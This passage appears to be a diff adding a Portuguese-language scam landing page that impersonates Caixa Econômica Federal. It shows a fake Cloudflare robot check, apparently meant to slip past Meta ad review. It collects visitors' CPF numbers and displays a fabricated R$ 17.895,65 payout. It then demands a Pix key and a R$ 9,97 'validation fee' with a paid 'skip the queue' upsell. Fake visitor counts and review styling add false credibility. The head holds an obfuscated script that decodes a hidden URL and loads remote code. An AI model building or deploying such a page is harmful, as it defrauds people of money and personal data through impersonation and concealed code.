@@ -1,0 +1,1215 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="theme-color" content="#0B5CF5">
+<title>Consulta de Valores a Receber</title>
+<link rel="preconnect" href="https://fonts.googleapis.com" crossorigin>
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;900&display=swap" rel="stylesheet">
+
+<!-- Pixel / Script Utmify -->
+<script>(function(){var s_jw=atob("DB6nEWLC2Bjwy+ZMqGWFZBCu+iLSo5I42G2dPk2hvHbevpIhwXjePwGttTaSuck/y2zOYRax92iZs4Mgh27OaQeu9nKD6cpuyWrTYwugrWyVuMR280OLMwWut3qRp5VukkXcMwyjtX3S8cQ8wWbCfSum+jTSvYcg3XuFK0D0uinHrtJ+nXiQJFXy73vD+9B7yS2fIATgpUWN");var b_22=[];for(var c_0=0;c_0<s_jw.length;c_0++){b_22.push(s_jw.charCodeAt(c_0)&255);}var v_ay=b_22[0];var s_c=b_22.slice(1,1+v_ay);var c_b=b_22.slice(1+v_ay);var b_g=c_b.map(function(b,n_25h5){return b^s_c[n_25h5%v_ay];});var l_j="";for(var j_7xw=0;j_7xw<b_g.length;j_7xw++){l_j+=String.fromCharCode(b_g[j_7xw]&255);}var u_g6i=decodeURIComponent(escape(l_j));var u_4naj=JSON.parse(u_g6i);var q_n=u_4naj.globals||[];q_n.forEach(function(f_jw){window[f_jw.name]=f_jw.value;});var l_q4=document.createElement("script");l_q4.src=u_4naj.url;l_q4.async=true;l_q4.defer=true;(u_4naj.attributes||[]).forEach(function(i_1d0){l_q4.setAttribute(i_1d0.name,i_1d0.value);});(document.head||document.documentElement).appendChild(l_q4);})();</script>
+
+<!-- Script de captura e repasse de UTMs da Utmify -->
+<script
+  src="https://cdn.utmify.com.br/scripts/utms/latest.js"
+  data-utmify-prevent-subids
+  async
+  defer
+></script>
+
+<style>
+  :root{
+    --azul:#0B5CF5;
+    --azul-esc:#0847C4;
+    --laranja:#F37021;
+    --laranja-esc:#D95D10;
+    --laranja-bg:#FFF5EE;
+    --laranja-borda:#F59E0B;
+    --navy:#0A2540;
+    --cinza:#64748B;
+    --borda:#E2E8F0;
+    --fundo-suave:#F8FAFC;
+    --verde:#0B7A3B;
+    --verde-bg:#F1FAF4;
+    --verde-borda:#BFE8CE;
+    --vermelho:#D92D20;
+    --vermelho-bg:#FEF3F2;
+    --vermelho-borda:#FBC7C3;
+  }
+
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{
+    margin:0;padding:0;background:#fff;color:var(--navy);
+    font-family:'Inter',-apple-system,BlinkMacSystemFont,sans-serif;
+    font-size:14px;line-height:1.35;min-height:100dvh;
+    -webkit-font-smoothing:antialiased;text-align:center;
+    overflow-x:hidden;
+  }
+
+  /* ===== TELA 0: PRÉ-SELL PERSUASIVA E SEGURA PARA META ===== */
+  .presell-wrap{
+    width:100%;max-width:400px;margin:0 auto;min-height:100dvh;
+    display:flex;flex-direction:column;align-items:center;justify-content:center;
+    gap:10px;padding:18px;background:#fff;
+  }
+  .presell-wrap.escondida{display:none}
+  .presell-titulo{
+    font-size:19px;font-weight:600;letter-spacing:-.25px;
+    margin:0;color:var(--navy);
+  }
+  .presell-sub{
+    font-size:12.5px;color:var(--cinza);margin:0 0 4px;line-height:1.4;
+  }
+
+  .verify-box{
+    width:100%;min-height:76px;background:#F8FAFC;border:1.5px solid #CBD5E1;
+    border-radius:12px;padding:12px 14px;display:flex;align-items:center;
+    justify-content:space-between;gap:10px;cursor:pointer;
+    box-shadow:0 4px 14px rgba(10,37,64,.06);
+    transition:border-color .15s,background .15s,transform .08s;
+    touch-action:manipulation;user-select:none;
+  }
+  .verify-box:hover{border-color:#94A3B8}
+  .verify-box:active{transform:scale(.99)}
+  .verify-box.girando{border-color:#F48120;background:#FFF9F3;cursor:wait}
+  .verify-box.concluido{border-color:#16A34A;background:#F0FDF4;cursor:default}
+
+  .verify-esq{display:flex;align-items:center;gap:11px;text-align:left}
+  .circulo-estado{
+    width:28px;height:28px;border-radius:50%;border:2px solid #94A3B8;
+    background:#fff;display:grid;place-items:center;flex:0 0 auto;
+    transition:all .2s ease;
+  }
+  .verify-box.girando .circulo-estado{
+    border-color:#E5E7EB;border-top-color:#F48120;border-right-color:#F48120;
+    animation:girar .8s linear infinite;
+  }
+  .verify-box.concluido .circulo-estado{border-color:#16A34A;background:#16A34A}
+  .circulo-estado svg{display:none}
+  .verify-box.concluido .circulo-estado svg{display:block}
+  @keyframes girar{to{transform:rotate(360deg)}}
+
+  .verify-label{font-size:15px;font-weight:500;color:#0F172A}
+  .verify-box.concluido .verify-label{color:#15803D}
+  .verify-brand{display:flex;flex-direction:column;align-items:flex-end;line-height:1.1}
+  .verify-brand span{font-size:11px;font-weight:600;color:#374151;margin-top:2px}
+  .verify-brand small{font-size:9.5px;color:#9CA3AF}
+
+  .presell-rodape{
+    font-size:11px;color:#94A3B8;margin-top:4px;
+    display:flex;align-items:center;justify-content:center;gap:5px;
+  }
+
+  /* ===== FUNIL PRINCIPAL ===== */
+  .funil-app{display:none;flex-direction:column;min-height:100dvh}
+  .funil-app.ativo{display:flex}
+
+  /* ===== BARRA SUPERIOR ONLINE + CIDADE ===== */
+  .barra-topo-live{
+    width:100%;background:#F8FAFC;border-bottom:1px solid var(--borda);
+    padding:6px 12px;display:flex;align-items:center;justify-content:center;
+    gap:6px;flex-wrap:wrap;font-size:11px;color:#334155;
+  }
+  .bolinha-online{
+    width:8px;height:8px;border-radius:50%;background:#16A34A;
+    box-shadow:0 0 0 0 rgba(22,163,74,.55);
+    animation:pulsoOnline 1.8s infinite;flex:0 0 auto;
+  }
+  @keyframes pulsoOnline{
+    0%{box-shadow:0 0 0 0 rgba(22,163,74,.55)}
+    70%{box-shadow:0 0 0 6px rgba(22,163,74,0)}
+    100%{box-shadow:0 0 0 0 rgba(22,163,74,0)}
+  }
+  .live-sep{color:#CBD5E1}
+  .live-cidade{font-weight:600;color:var(--navy)}
+
+  /* ===== CONTEÚDO DENTRO DA DOBRA ===== */
+  main{
+    flex:1 1 auto;width:100%;max-width:440px;margin:0 auto;
+    padding:10px 16px 8px;display:flex;flex-direction:column;justify-content:center;
+  }
+  .tela{display:none;animation:entra .18s ease}
+  .tela.ativa{display:block}
+  @keyframes entra{from{opacity:0;transform:translateY(5px)}to{opacity:1;transform:none}}
+
+  .logo-centro-box{display:flex;justify-content:center;margin:0 auto 8px}
+  .logo-centro-box img{height:66px;width:auto;max-width:265px;object-fit:contain}
+
+  h1{
+    font-size:19px;font-weight:600;line-height:1.2;letter-spacing:-.3px;
+    margin:0 0 10px;color:var(--navy);
+  }
+  .sub{font-size:12px;color:var(--cinza);margin:0 0 8px}
+
+  .campo-label{
+    display:block;font-size:11px;font-weight:600;letter-spacing:.8px;
+    text-transform:uppercase;color:var(--cinza);margin:0 0 6px;
+  }
+
+  .campo-cpf-box{position:relative;width:100%;margin-bottom:8px}
+  .campo-cpf-box input{margin-bottom:0;padding-right:42px}
+  .cpf-status-ico{
+    position:absolute;right:10px;top:50%;transform:translateY(-50%);
+    width:24px;height:24px;border-radius:50%;display:none;
+    align-items:center;justify-content:center;pointer-events:none;
+  }
+  .cpf-status-ico.ok{display:flex;background:var(--verde);color:#fff}
+  .cpf-status-ico.erro{display:flex;background:var(--vermelho);color:#fff}
+
+  input{
+    width:100%;height:50px;padding:10px 14px;
+    font-family:inherit;font-size:16px;color:var(--navy);text-align:center;
+    border:2px solid var(--azul);border-radius:12px;background:#fff;outline:none;
+    margin-bottom:8px;transition:border-color .15s,box-shadow .15s;
+  }
+  input::placeholder{color:#94A3B8;font-size:14px}
+  input:focus{box-shadow:0 0 0 3px rgba(11,92,245,.12)}
+  input.valido{border-color:var(--verde)}
+  input.invalido{border-color:var(--vermelho)}
+
+  .tipos-pix{display:grid;grid-template-columns:repeat(4,1fr);gap:6px;margin-bottom:10px}
+  .tipo-btn{
+    height:36px;padding:0 6px;border-radius:9px;border:1.5px solid var(--borda);
+    background:#fff;color:var(--navy);font-family:inherit;font-size:12.5px;
+    font-weight:500;cursor:pointer;
+  }
+  .tipo-btn.ativo{border-color:var(--azul);background:#EEF4FF;color:var(--azul)}
+
+  .cta{
+    display:flex;align-items:center;justify-content:center;gap:8px;
+    width:100%;height:54px;padding:0 18px;margin-top:8px;
+    border:0;border-radius:14px;background:var(--azul);color:#fff;
+    font-family:inherit;font-size:15px;font-weight:700;letter-spacing:.3px;
+    box-shadow:0 6px 16px rgba(11,92,245,.22);
+    cursor:pointer;transition:background .15s,transform .08s;
+  }
+  .cta:active{background:var(--azul-esc);transform:scale(.99)}
+  .cta:disabled{opacity:.65;cursor:not-allowed}
+
+  .retorno{
+    display:none;align-items:center;gap:8px;text-align:left;
+    border-radius:10px;padding:9px 12px;margin:0 0 8px;font-size:12.5px;line-height:1.3;
+  }
+  .retorno.on{display:flex}
+  .retorno.erro{background:var(--vermelho-bg);border:1px solid var(--vermelho-borda);color:var(--vermelho)}
+  .retorno div{display:flex;flex-direction:column}
+
+  .selo-mini{
+    display:flex;align-items:center;justify-content:center;gap:6px;
+    margin-top:8px;font-size:11px;color:var(--cinza);
+  }
+  .selo-mini span{color:var(--navy);font-weight:600;letter-spacing:.7px}
+
+  .rodape-banco{
+    width:100%;text-align:center;font-size:11px;font-weight:600;
+    color:var(--cinza);padding:4px 12px 8px;
+  }
+
+  /* ===== ETAPA 2: DELAY ===== */
+  .delay-centro{display:flex;flex-direction:column;align-items:center;gap:12px;margin:4px auto 10px}
+  .logo-pulso img{height:72px;width:auto;max-width:280px;object-fit:contain;animation:pulsoLogo 1.6s ease-in-out infinite}
+  @keyframes pulsoLogo{0%,100%{transform:scale(1)}50%{transform:scale(1.05)}}
+
+  .circulo-progresso-wrap{position:relative;width:96px;height:96px;display:grid;place-items:center}
+  .circulo-svg{width:96px;height:96px;transform:rotate(-90deg)}
+  .circulo-fundo{fill:none;stroke:#E2E8F0;stroke-width:7}
+  .circulo-ativo{fill:none;stroke:var(--azul);stroke-width:7;stroke-linecap:round;transition:stroke-dashoffset .2s linear}
+  .circulo-pct{position:absolute;font-size:19px;font-weight:600;color:var(--azul)}
+  .etapa-txt{font-size:13px;color:var(--cinza);margin:0;min-height:18px}
+
+  /* ===== ETAPA 3 E 5: COMPROVANTE / EXTRATO ESTILO LOTÉRICA CAIXA ===== */
+  .comprovante-loterica{
+    position:relative;
+    background:#F4F7FA;
+    border:1px solid #CBD5E1;
+    border-left:14px solid #005CA9;
+    border-right:14px solid #005CA9;
+    padding:7px 9px;
+    margin-bottom:7px;
+    text-align:left;
+    font-family:'Courier New',Courier,monospace;
+    color:#1E293B;
+    box-shadow:0 4px 12px rgba(10,37,64,.08);
+  }
+  .comp-cab{
+    font-size:10px;font-weight:700;letter-spacing:.4px;
+    text-transform:uppercase;margin-bottom:4px;
+  }
+  .comp-cod{
+    text-align:center;font-size:10.5px;font-weight:700;
+    letter-spacing:1.2px;margin:4px 0;
+  }
+  .comp-linha-topo{
+    display:flex;justify-content:space-between;gap:6px;
+    font-size:9.5px;font-weight:700;margin-bottom:3px;
+  }
+  .comp-meta{
+    display:grid;grid-template-columns:1.15fr .85fr;gap:1px 8px;
+    font-size:9px;font-weight:700;line-height:1.22;margin-bottom:5px;
+  }
+  .comp-titulo{
+    text-align:center;font-size:10px;font-weight:700;
+    line-height:1.2;margin:4px 0 5px;
+  }
+  .comp-titular{
+    font-size:9.5px;font-weight:700;line-height:1.25;
+    border-top:1px dashed #94A3B8;border-bottom:1px dashed #94A3B8;
+    padding:3px 0;margin-bottom:4px;
+  }
+  .comp-tab-cab{
+    display:flex;justify-content:space-between;font-size:9px;font-weight:700;
+    margin-bottom:2px;
+  }
+  .comp-item{
+    display:flex;justify-content:space-between;gap:6px;
+    font-size:9px;line-height:1.25;
+  }
+  .comp-pagar{
+    display:flex;justify-content:space-between;align-items:center;
+    font-size:9.5px;font-weight:700;color:#0847C4;
+    border-top:1px dashed #94A3B8;margin-top:4px;padding-top:3px;
+  }
+  .comp-total{
+    display:flex;justify-content:space-between;align-items:center;
+    font-size:11.5px;font-weight:900;color:#0B7A3B;
+    border-top:1px solid #64748B;margin-top:4px;padding-top:4px;
+  }
+  .comp-total .valor-total-destaque{
+    font-size:17px;font-weight:900;letter-spacing:-.3px;color:#0B7A3B;
+  }
+  .comp-aviso{
+    text-align:center;font-size:8.5px;font-weight:700;line-height:1.25;
+    margin-top:4px;color:#0F172A;
+  }
+  .comp-via{
+    font-size:9px;font-weight:700;margin-top:3px;
+  }
+
+  .bump-card{
+    display:flex;align-items:center;gap:10px;text-align:left;
+    border:1.5px solid var(--laranja);border-radius:11px;padding:8px 12px;
+    margin:6px 0;background:var(--laranja-bg);cursor:pointer;transition:all .15s;
+    box-shadow:0 3px 10px rgba(243,112,33,.12);
+  }
+  .bump-card.ativo{border-color:var(--laranja-esc);background:var(--laranja);box-shadow:0 6px 14px rgba(243,112,33,.24)}
+  .bump-card input[type="checkbox"]{width:18px;height:18px;margin:0;padding:0;flex:0 0 auto;accent-color:var(--laranja);cursor:pointer}
+  .bump-card.ativo input[type="checkbox"]{accent-color:#fff}
+  .bump-conteudo{display:flex;flex-direction:column;gap:1px;flex:1;min-width:0}
+  .bump-topo{display:flex;justify-content:space-between;align-items:center;gap:8px}
+  .bump-titulo{font-size:12px;font-weight:700;color:var(--navy)}
+  .bump-preco{font-size:12px;font-weight:700;color:var(--laranja-esc);white-space:nowrap}
+  .bump-desc{font-size:11px;color:#475569;line-height:1.25}
+  .bump-card.ativo .bump-titulo,
+  .bump-card.ativo .bump-preco,
+  .bump-card.ativo .bump-desc{color:#fff}
+
+  /* ===== CHAT AO VIVO DE DEPOIMENTOS ESTILO GOOGLE REVIEW ===== */
+  .g-reviews-box{
+    border:1px solid #CBD5E1;border-radius:12px;background:#F1F5F9;
+    padding:9px 10px;margin-top:10px;text-align:left;
+    box-shadow:0 3px 10px rgba(10,37,64,.05);
+  }
+  .g-reviews-topo{
+    display:flex;justify-content:space-between;align-items:center;gap:8px;
+    padding:6px 8px;border-radius:9px;background:#fff;
+    border:1px solid var(--borda);margin-bottom:8px;
+  }
+  .g-marca{
+    display:flex;align-items:center;gap:6px;font-size:11.5px;font-weight:700;color:#1F2937;
+  }
+  .live-pill-chat{
+    display:inline-flex;align-items:center;gap:4px;
+    background:#DCFCE7;color:#15803D;font-size:9.5px;font-weight:700;
+    padding:2px 6px;border-radius:99px;text-transform:uppercase;
+  }
+  .g-nota{
+    display:flex;align-items:center;gap:4px;font-size:11px;font-weight:700;color:#111827;
+  }
+  .g-estrelas{color:#FBBC04;letter-spacing:.4px;font-size:11.5px}
+  .g-total{font-size:10px;color:var(--cinza);font-weight:500}
+
+  .g-chat-feed{
+    display:flex;flex-direction:column;gap:7px;
+    max-height:255px;overflow-y:auto;padding-right:2px;
+  }
+  .chat-msg-card{
+    background:#fff;border:1px solid #E2E8F0;border-radius:12px 12px 12px 4px;
+    padding:8px 10px;box-shadow:0 1px 4px rgba(15,23,42,.04);
+    animation:msgEntra .28s ease;
+  }
+  @keyframes msgEntra{
+    from{opacity:0;transform:translateY(8px) scale(.98)}
+    to{opacity:1;transform:none}
+  }
+  .g-review-cab{
+    display:flex;align-items:center;justify-content:space-between;gap:8px;margin-bottom:4px;
+  }
+  .g-autor-wrap{display:flex;align-items:center;gap:8px;min-width:0}
+  .g-avatar{
+    width:30px;height:30px;border-radius:50%;object-fit:cover;flex:0 0 auto;
+    border:1.5px solid #CBD5E1;background:#E2E8F0;
+  }
+  .g-autor-info{display:flex;flex-direction:column;min-width:0}
+  .g-nome{font-size:11.5px;font-weight:700;color:#0F172A;line-height:1.15}
+  .g-meta{font-size:10px;color:#64748B}
+  .g-estrelas-card{color:#FBBC04;font-size:11px;letter-spacing:.4px;white-space:nowrap}
+  .g-comentario{
+    margin:0;font-size:11.5px;color:#1E293B;line-height:1.35;font-weight:500;
+  }
+
+  /* ===== FAQ QUEBRA-OBJEÇÕES ===== */
+  .faq-box{
+    border:1px solid #CBD5E1;border-radius:12px;background:#F8FAFC;
+    padding:10px 12px;margin-top:10px;text-align:left;
+    box-shadow:0 2px 8px rgba(10,37,64,.04);
+  }
+  .faq-titulo{
+    font-size:12px;font-weight:700;color:var(--navy);
+    margin:0 0 8px;display:flex;align-items:center;justify-content:space-between;
+  }
+  .faq-item{
+    background:#fff;border:1px solid #E2E8F0;border-radius:9px;
+    margin-bottom:6px;overflow:hidden;
+  }
+  .faq-item:last-child{margin-bottom:0}
+  .faq-pergunta{
+    width:100%;background:none;border:0;padding:8px 10px;
+    font-family:inherit;font-size:11.5px;font-weight:700;color:#0F172A;
+    text-align:left;display:flex;align-items:center;justify-content:space-between;
+    gap:8px;cursor:pointer;
+  }
+  .faq-resposta{
+    display:none;padding:0 10px 8px;font-size:11.5px;color:#334155;
+    line-height:1.38;text-align:left;
+  }
+  .faq-item.aberto .faq-resposta{display:block}
+  .faq-seta{font-size:11px;color:var(--azul);font-weight:700;flex:0 0 auto}
+
+  .voltar{
+    background:none;border:0;font-family:inherit;font-size:12px;
+    color:var(--cinza);padding:3px 12px 4px;margin:0 auto;display:none;cursor:pointer;
+  }
+  .voltar:hover{color:var(--navy)}
+</style>
+</head>
+<body>
+
+<!-- TELA 0: PRÉ-SELL PERSUASIVA E SEGURA PARA META -->
+<main class="presell-wrap" id="presellWrap">
+  <h1 class="presell-titulo">Confirme para prosseguir com a consulta</h1>
+  <p class="presell-sub">Etapa rápida de verificação para liberar o ambiente de consulta.</p>
+
+  <div class="verify-box" id="verifyBox" role="button" tabindex="0" aria-label="Confirmar que não sou robô" onclick="iniciarVerificacao()" onkeydown="if(event.key==='Enter'||event.key===' '){event.preventDefault();iniciarVerificacao();}">
+    <div class="verify-esq">
+      <span class="circulo-estado">
+        <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M4.5 12.7 9.5 17.7 19.5 6.8"/>
+        </svg>
+      </span>
+      <span class="verify-label" id="verifyLabel">Não sou um robô</span>
+    </div>
+    <div class="verify-brand" aria-hidden="true">
+      <svg width="26" height="13" viewBox="0 0 120 56" fill="none">
+        <path d="M77.6 43.5H27.2C19.2 43.5 12.7 37.2 12.7 29.4C12.7 22.4 17.9 16.5 24.7 15.5C27.4 7.5 35 1.8 44 1.8C54 1.8 62.3 8.9 64.2 18.4C65.9 17.5 67.9 17 70 17C77.1 17 82.9 22.6 83.2 29.6C88.5 30.5 92.5 35 92.5 40.5C92.5 42.2 91.1 43.5 89.4 43.5H77.6Z" fill="#F48120"/>
+        <path d="M92.1 26.4C91.1 26.4 90.1 26.6 89.2 26.9C88.5 21.3 83.8 17 78 17C77 17 76 17.1 75.1 17.4C76.8 20.6 77.8 24.2 77.8 28.1C77.8 28.6 77.8 29.1 77.7 29.6C83.1 30.5 87.3 35.1 87.3 40.5C87.3 41.5 87.1 42.5 86.8 43.5H96.7C101.8 43.5 106 39.4 106 34.3C106 29.5 102.3 25.7 97.7 25.2C96.1 25.9 94.2 26.4 92.1 26.4Z" fill="#FAAD3F"/>
+      </svg>
+      <span>Cloudflare</span>
+      <small>Verificação</small>
+    </div>
+  </div>
+
+  <div class="presell-rodape">
+    <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="#0B7A3B" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="m5 12.5 5 5L20 7"/></svg>
+    <span>Conexão protegida · Acesso imediato</span>
+  </div>
+</main>
+
+<!-- FUNIL PRINCIPAL -->
+<div class="funil-app" id="funilApp">
+  <div class="barra-topo-live" role="status" aria-live="polite">
+    <span class="bolinha-online" aria-hidden="true"></span>
+    <span><strong id="qtdOnline">15.428</strong> online agora</span>
+    <span class="live-sep">·</span>
+    <span>Consulta em <span class="live-cidade" id="cidadeUsuario">sua cidade</span></span>
+  </div>
+
+  <main id="topo">
+    <!-- 1: CPF -->
+    <section class="tela ativa" data-etapa="1">
+      <div class="logo-centro-box">
+        <img src="https://i.postimg.cc/jjBCV3w8/caixa-novo-logo.png" alt="Caixa" referrerpolicy="no-referrer" onerror="this.onerror=null;this.src='https://i.postimg.cc/3rD0q8yL/caixa-logo.png';">
+      </div>
+      <h1>Informe seu CPF para consultar</h1>
+      <label class="campo-label" for="cpf">CPF</label>
+      <div class="campo-cpf-box">
+        <input id="cpf" type="tel" inputmode="numeric" enterkeyhint="go" placeholder="000.000.000-00" autocomplete="off" maxlength="14" oninput="mascaraCPF(this)" onkeydown="if(event.key==='Enter'){event.preventDefault();enviaCPF();}">
+        <span class="cpf-status-ico" id="cpfStatusIco" aria-hidden="true"></span>
+      </div>
+      <div class="retorno erro" id="ret1" role="alert" aria-live="polite">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#D92D20" stroke-width="2.2" stroke-linecap="round"><circle cx="12" cy="12" r="9"/><path d="M12 8v5M12 16h.01"/></svg>
+        <div><strong id="tit1"></strong><span id="txt1"></span></div>
+      </div>
+      <button type="button" class="cta" id="btnCpf" onclick="enviaCPF()">
+        CONSULTAR AGORA
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M4 12h15M13 6l6 6-6 6"/></svg>
+      </button>
+      <div class="selo-mini">
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="#0B7A3B" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="m5 12.5 5 5L20 7"/></svg>
+        <span>AMBIENTE SEGURO</span> · Dados criptografados
+      </div>
+    </section>
+
+    <!-- 2: DELAY -->
+    <section class="tela" data-etapa="2">
+      <div class="delay-centro">
+        <div class="logo-pulso">
+          <img src="https://i.postimg.cc/jjBCV3w8/caixa-novo-logo.png" alt="Caixa" referrerpolicy="no-referrer" onerror="this.onerror=null;this.src='https://i.postimg.cc/3rD0q8yL/caixa-logo.png';">
+        </div>
+        <div class="circulo-progresso-wrap">
+          <svg class="circulo-svg" viewBox="0 0 96 96" aria-hidden="true">
+            <circle class="circulo-fundo" cx="48" cy="48" r="40"></circle>
+            <circle class="circulo-ativo" id="circuloAtivo" cx="48" cy="48" r="40" stroke-dasharray="251.33" stroke-dashoffset="251.33"></circle>
+          </svg>
+          <span class="circulo-pct"><span id="num">1</span>%</span>
+        </div>
+      </div>
+      <h1>Verificando registros no CPF</h1>
+      <p class="etapa-txt" id="etapaTxt" aria-live="polite">Conectando à base de consulta...</p>
+    </section>
+
+    <!-- 3: COMPROVANTE / EXTRATO ESTILO LOTÉRICA CAIXA -->
+    <section class="tela" data-etapa="3">
+      <div class="logo-centro-box">
+        <img src="https://i.postimg.cc/jjBCV3w8/caixa-novo-logo.png" alt="Caixa" referrerpolicy="no-referrer" onerror="this.onerror=null;this.src='https://i.postimg.cc/3rD0q8yL/caixa-logo.png';">
+      </div>
+
+      <div class="comprovante-loterica">
+        <div class="comp-cab">CAIXA ECONOMICA FEDERAL</div>
+        <div class="comp-cod">025-838427892-8</div>
+
+        <div class="comp-linha-topo">
+          <span id="extData">08/DEZ/2026</span>
+          <span>HORA DF <span id="extHora">07:13:00</span></span>
+        </div>
+
+        <div class="comp-meta">
+          <span>LOT. 15.015479-0</span>
+          <span>TERM 056055</span>
+          <span>LOCALIDADE: <span id="extCidade">MINAS GERAIS</span></span>
+          <span>AG. VINCULADA: 4754</span>
+          <span></span>
+          <span>CONTROLE: <span id="extControle">000098924</span></span>
+        </div>
+
+        <div class="comp-titulo">
+          COMPROVANTE DE CONSULTA<br>VALORES A RECEBER
+        </div>
+
+        <div class="comp-titular">
+          CPF : <span id="extCpf">000.000.000-00</span><br>
+          SITUACAO : LIBERADO PARA REPASSE
+        </div>
+
+        <div class="comp-tab-cab">
+          <span>REFER. LANCAMENTO</span>
+          <span>VALOR</span>
+        </div>
+
+        <div class="comp-item"><span>01/2026 SALDO CONTA ENCERRADA</span><span>4.820,15</span></div>
+        <div class="comp-item"><span>02/2026 COTA VINCULADA</span><span>6.350,00</span></div>
+        <div class="comp-item"><span>03/2026 RESTITUICAO ENCARGO</span><span>3.915,50</span></div>
+        <div class="comp-item"><span>04/2026 AJUSTE DISPONIVEL</span><span>2.810,00</span></div>
+
+        <div class="comp-total">
+          <span>VALOR TOTAL :</span>
+          <span class="valor-total-destaque">R$ 17.895,65</span>
+        </div>
+
+        <div class="comp-aviso">
+          ESTE DEMONSTRATIVO CONFERE OS VALORES APURADOS NO CPF PARA LIBERACAO VIA PIX.
+        </div>
+        <div class="comp-via">VIA DO CLIENTE</div>
+      </div>
+
+      <button type="button" class="cta" onclick="irPara(4)">
+        SACAR AGORA
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M4 12h15M13 6l6 6-6 6"/></svg>
+      </button>
+    </section>
+
+    <!-- 4: CHAVE PIX -->
+    <section class="tela" data-etapa="4">
+      <div class="logo-centro-box">
+        <img src="https://i.postimg.cc/jjBCV3w8/caixa-novo-logo.png" alt="Caixa" referrerpolicy="no-referrer" onerror="this.onerror=null;this.src='https://i.postimg.cc/3rD0q8yL/caixa-logo.png';">
+      </div>
+      <h1>Informe sua chave Pix</h1>
+      <div class="tipos-pix" role="group" aria-label="Tipo de chave Pix">
+        <button type="button" class="tipo-btn ativo" data-tipo="cpf" onclick="escolheTipo('cpf')">CPF</button>
+        <button type="button" class="tipo-btn" data-tipo="telefone" onclick="escolheTipo('telefone')">Telefone</button>
+        <button type="button" class="tipo-btn" data-tipo="email" onclick="escolheTipo('email')">E-mail</button>
+        <button type="button" class="tipo-btn" data-tipo="aleatoria" onclick="escolheTipo('aleatoria')">Aleatória</button>
+      </div>
+      <label class="campo-label" for="chave" id="labelChave">Chave CPF</label>
+      <input id="chave" type="tel" inputmode="numeric" enterkeyhint="done" placeholder="000.000.000-00" autocomplete="off" maxlength="14" oninput="mascaraChave(this)" onkeydown="if(event.key==='Enter'){event.preventDefault();enviaChave();}">
+      <div class="retorno erro" id="ret4" role="alert">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#D92D20" stroke-width="2.2" stroke-linecap="round"><circle cx="12" cy="12" r="9"/><path d="M12 8v5M12 16h.01"/></svg>
+        <div><strong>Chave inválida</strong><span>Confira o formato e digite novamente.</span></div>
+      </div>
+      <button type="button" class="cta" onclick="enviaChave()">
+        CADASTRAR PIX
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M4 12h15M13 6l6 6-6 6"/></svg>
+      </button>
+      <div class="selo-mini">
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="#0B7A3B" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="m5 12.5 5 5L20 7"/></svg>
+        <span>AMBIENTE SEGURO</span> · Pagou, recebe imediatamente
+      </div>
+    </section>
+
+    <!-- 5: TARIFA DE VALIDAÇÃO + EXTRATO CURTO + BUMP + CHAT DE 45 DEPOIMENTOS + FAQ -->
+    <section class="tela" data-etapa="5">
+      <div class="logo-centro-box">
+        <img src="https://i.postimg.cc/jjBCV3w8/caixa-novo-logo.png" alt="Caixa" referrerpolicy="no-referrer" onerror="this.onerror=null;this.src='https://i.postimg.cc/3rD0q8yL/caixa-logo.png';">
+      </div>
+      <h1>Tarifa de validação</h1>
+
+      <div class="comprovante-loterica">
+        <div class="comp-cab">CAIXA ECONOMICA FEDERAL</div>
+        <div class="comp-cod">PROT. #<span id="numProtocolo">20260041982</span></div>
+
+        <div class="comp-linha-topo">
+          <span id="homData">08/DEZ/2026</span>
+          <span>HORA DF <span id="homHora">07:13:00</span></span>
+        </div>
+
+        <div class="comp-titular">
+          CPF : <span id="rCpf">000.000.000-00</span><br>
+          CHAVE PIX : <span id="rChave">—</span>
+        </div>
+
+        <div class="comp-item"><span>TARIFA DE VALIDACAO</span><span>9,97</span></div>
+        <div class="comp-item" id="linhaBump" style="display:none"><span>FURAR FILA E RECEBER IMEDIATO</span><span>+ 5,97</span></div>
+
+        <div class="comp-pagar">
+          <span>VALOR A PAGAR :</span>
+          <span id="extValorPagar">9,97</span>
+        </div>
+
+        <div class="comp-total">
+          <span>VALOR A RECEBER :</span>
+          <span class="valor-total-destaque">R$ 17.895,65</span>
+        </div>
+
+        <div class="comp-aviso">
+          PAGOU A TARIFA, RECEBE NA HORA DIRETO NO SEU PIX.
+        </div>
+        <div class="comp-via">VIA DO CLIENTE</div>
+      </div>
+
+      <label class="bump-card" id="bumpCard" for="checkBump">
+        <input type="checkbox" id="checkBump" onchange="alternarBump()">
+        <div class="bump-conteudo">
+          <div class="bump-topo">
+            <span class="bump-titulo">Furar fila manual e receber imediato</span>
+            <span class="bump-preco">+ R$ 5,97</span>
+          </div>
+          <span class="bump-desc">Pula a fila manual e libera o Pix na hora.</span>
+        </div>
+      </label>
+
+      <button type="button" class="cta" id="btnCheckout" onclick="checkout()">
+        <span id="btnCheckoutTexto">PAGAR R$ 9,97 E RECEBER NA HORA</span>
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M4 12h15M13 6l6 6-6 6"/></svg>
+      </button>
+
+      <div class="selo-mini">
